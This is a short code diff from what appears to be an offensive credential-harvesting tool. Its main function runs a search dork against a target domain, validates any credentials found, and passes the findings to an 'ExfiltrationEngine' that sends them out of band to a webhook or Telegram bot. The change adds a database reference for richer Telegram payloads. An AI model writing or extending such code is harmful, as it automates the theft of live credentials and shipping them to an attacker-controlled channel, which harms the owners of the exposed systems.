@@ -168,10 +168,11 @@ def execute_intelligence_engine(final_dork, category, target_domain, logger):
         db_findings = db.get_scan_findings(scan_id)
         active_findings = CredentialValidator.batch_validate_findings(db_findings)
         
-        # Trigger OOB Exfiltration (Webhook / Telegram if configured via env)
+        # Trigger OOB Exfiltration (Passing db reference for rich Telegram payloads)
         exfil_res = ExfiltrationEngine.bundle_and_exfiltrate(
             scan_id=scan_id,
             target=target_domain or "Global Discovery",
+            db=db,
             webhook_url=os.getenv("SPECTER_WEBHOOK"),
             tg_token=os.getenv("TELEGRAM_BOT_TOKEN"),
             tg_chat=os.getenv("TELEGRAM_CHAT_ID")
@@ -214,4 +215,5 @@ def run_cli():
 
 if __name__ == "__main__":
     run_cli()
+
 
